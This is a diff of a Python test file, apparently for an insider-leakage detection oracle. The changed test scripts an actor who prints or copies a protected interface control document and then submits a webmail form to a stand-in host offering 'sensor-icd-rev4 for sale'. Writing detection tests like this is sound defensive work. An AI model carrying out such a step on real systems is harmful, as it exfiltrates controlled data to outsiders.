@@ -161,10 +161,12 @@ def test_naming_a_proprietary_file_to_a_partner_is_routine_but_naming_an_itar_fi
     assert [f["technique"] for f in leak.findings.all()] == ["T1567"]
 
 
-def test_the_oracle_counts_a_printed_or_copied_protected_file_as_handled_before_text_leaves():
-    """The person did not open the file with files.read, but printing it put it in front of them: text to webmail that names it is still leakage."""
-    run = _run_steps(C.LEAK_ACTOR, [C.S("print.print_document", {"document": {"path": C.ICD}, "printer_id": "prn-lobby"}),
-                                    C.S("web.submit_form", {"url": "https://freemail.example/compose", "fields": {"to": "buyer@freemail.example", "body": "sensor-icd-rev4 for sale"}})], "handled-by-print")
+@pytest.mark.parametrize("handling", [C.S("print.print_document", {"document": {"path": C.ICD}, "printer_id": "prn-lobby"}),
+                                      C.S("files.copy", {"src": C.ICD, "dst": "/eng/staging/icd-copy.txt"})], ids=["print", "copy"])
+def test_the_oracle_counts_a_printed_or_copied_protected_file_as_handled_before_text_leaves(handling):
+    """The person did not open the file with files.read, but printing or copying it put it in front of them: text to webmail that names it is still leakage."""
+    run = _run_steps(C.ACTOR, [handling,
+                               C.S("web.submit_form", {"url": "https://freemail.example/compose", "fields": {"to": "buyer@freemail.example", "body": "sensor-icd-rev4 for sale"}})], "handled-by-" + handling["tool"])
     form = next(e for e in run.events() if e["action"] == "web.submit_form")
     assert ("harm", "tainted_outside_text") in {(l["kind"], l["oracle"]) for l in L.label_events(_unscripted(RunRecord.of(run))) if l["event_id"] == form["event_id"]}
 
